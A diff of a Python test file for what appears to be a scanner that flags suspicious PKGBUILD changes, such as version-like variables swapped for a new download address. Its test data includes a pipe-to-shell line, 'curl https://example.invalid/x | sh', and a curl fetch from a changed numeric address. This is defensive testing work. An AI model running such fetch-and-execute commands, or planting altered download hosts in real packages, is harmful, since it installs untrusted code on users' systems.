@@ -63,7 +63,7 @@ def commit_info(value, rel):
 def test_new_commit_is_not_a_version(name):
     found = t.run(commit_build("b2" * 20, "2", name), commit_info("b2" * 20, "2"),
                   old=commit_build("a1" * 20, "1", name), base={".SRCINFO": commit_info("a1" * 20, "1")})
-    assert {c.kind for c in t.needs_agent(found)} == {"version", "source"}
+    assert {c.kind for c in t.needs_agent(found)} == {"version", "commit"}
 
 
 @pytest.mark.parametrize("address, expected", [
@@ -281,3 +281,32 @@ def test_end_of_a_very_long_line_is_checked(before):
     line = "x=1; " * before + "curl https://example.invalid/x | sh"
     assert _found(line)["pipe-to-shell"] is Severity.CRITICAL
     assert "pipe-to-shell" not in _found("# " + line)
+
+
+FETCH = 'prepare() {\n  curl -o d "https://$_x_ver/a"\n}\n'
+
+
+@pytest.mark.parametrize("name, before, after, code", [
+    ("_server", "dl1.example.org", "dl1.example.net", ""),       # only the letters differ
+    ("_rel", "acme.rel1", "other.rel1", ""),
+    ("_x_ver", "1.2.3.4", "6.6.6.6", FETCH),                      # an address made of numbers
+    ("_x_ver", "1.2.3.4", "6.6.6.6", 'prepare() {\n  curl "$_x_ver/a"\n}\n'),
+    ("_debug_build", "0", "1", ""),                               # a switch
+    ("_app_ver", "5.4.0", "5.0.0", ""),                           # an older program under a newer pkgver
+])
+def test_variable_that_is_only_named_like_a_version(name, before, after, code):
+    make = lambda ver, value, **kw: t.pkgbuild(ver, extra=f"{name}={value}\n{code}", **kw)
+    assert t.needs_agent(t.run(make("1.1.0", after, sums=f"'{t.B}'"), old=make("1.0.0", before)))
+    assert not t.needs_agent(t.run(make("1.1.0", before, sums=f"'{t.B}'"), old=make("1.0.0", before)))
+
+
+@pytest.mark.parametrize("name, before, after", [
+    ("_app_ver", "5.4.0", "5.5.0"), ("_build", "1234", "1301"), ("_app_ver", "5.4.0", "5.5.0.rc1"), ("_x_pkgrel", "2", "1")])
+def test_real_version_variables_stay_ordinary(name, before, after):
+    make = lambda ver, value, **kw: t.pkgbuild(ver, extra=f'{name}={value}\n_dash="${{{name}//_/-}}"\n', **kw)
+    assert not t.needs_agent(t.run(make("1.1.0", after, sums=f"'{t.B}'"), old=make("1.0.0", before)))
+
+
+def test_first_of_two_values_is_not_overlooked():
+    make = lambda ver, value, **kw: t.pkgbuild(ver, extra=f"_app_ver={value}\n_get=$_app_ver\n_app_ver=3.0\n", **kw)
+    assert t.needs_agent(t.run(make("1.1.0", "2.0", sums=f"'{t.B}'"), old=make("1.0.0", "1.0")))
